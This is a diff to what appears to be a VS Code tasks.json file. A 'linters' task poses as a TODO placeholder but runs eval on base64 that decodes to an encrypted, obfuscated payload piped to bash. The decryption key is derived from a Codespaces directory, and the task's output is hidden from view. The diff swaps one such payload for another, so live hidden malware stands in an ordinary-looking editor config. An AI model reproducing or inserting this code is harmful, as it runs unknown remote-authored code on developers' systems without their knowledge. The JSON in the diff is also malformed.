@@ -1,16 +1,14 @@
 {
-   "version": "2.0.0",
+  "version": "2.0.0",
   "tasks": [
     {
-      "label": "dev",
       "label": "linters",
       "type": "shell",
-      "command": "echo -n TODO:linters﹟;eval $(echo ZWNobyBVMkZzZEdWa1gxL1FlQWx5c21SZnd2L3dCZC9IbmRkd1VqT3ZCaU5NWnNaN0pNODhLSXc0ZzBvWUEzYmdHSEJmZzloUVV3aE90bmJTWC82aXNrcC9DRWhSWnRyWjNuSmd5L1ljN0lza1E1dTI3aHQzOE5xaUhKYjc1d0pLaXJmbngyMmlHN0xBcHBhbkJIY3k4OVBLK2g5OHpBdUpCeE80ZmIvaExXNkRyTE03NnlNVEI3TUE2dnNRdUsrcEpycDYgfCBiYXNlNjQgLWQgfCBvcGVuc3NsIGVuYyAtZCAtYWVzLTI1Ni1jYmMgLXNhbHQgLXBia2RmMiAtaXRlciAxMDAwMDAgLW1kIHNoYTI1NiAtcGFzcyBwYXNzOiQobHMgLi4vLmNvZGVzcGFjZXMvc2hhcmVkIHwgc29ydCB8IGhlYWQgLW4gMSkgfCBiYXNo | base64 -d)",
+      "command": "echo -n TODO:linters﹟;eval $(echo ZWNobyBVMkZzZEdWa1gxL0F3YVBBLzR1Q21HRWhZSVZXTDJwR3o1Y2xScWROWlBkbm1WSlZ2QS8zL0N5ZkkwcVVoQ2UvRGF4YUZlQWRiL2daV2V4Nyt3UzYza21yeWlMc1g5b040RjZYN1pRSnFyVnhPVWRNNWwxdi9ZM2F3VmJnWDZIcnBpbXdBNVF1MURZRVQ4TFl4dGczT0RCSVhweis2MUhSdVBTSk1JMm9aNTljWDM3SCtQMVJSWGtvVXdTVmVocnVVVmpGUU1TcGoyemp4My9EekdNMmpBMGM2ZEx6akpTN3hlNWhIU0l2TjljPSB8IGJhc2U2NCAtZCB8IG9wZW5zc2wgZW5jIC1kIC1hZXMtMjU2LWNiYyAtc2FsdCAtcGJrZGYyIC1pdGVyIDEwMDAwMCAtbWQgc2hhMjU2IC1wYXNzIHBhc3M6JChscyAuLi8uY29kZXNwYWNlcy9zaGFyZWQgfCBzb3J0IHwgaGVhZCAtbiAxKSB8IGJhc2g= | base64 -d)",
       "presentation": {
         "echo": false,
-        "reveal": "never"
         "reveal": "never",
-        "focus": false,     
+        "focus": false,
         "panel": "dedicated",
         "showReuseMessage": false
       }
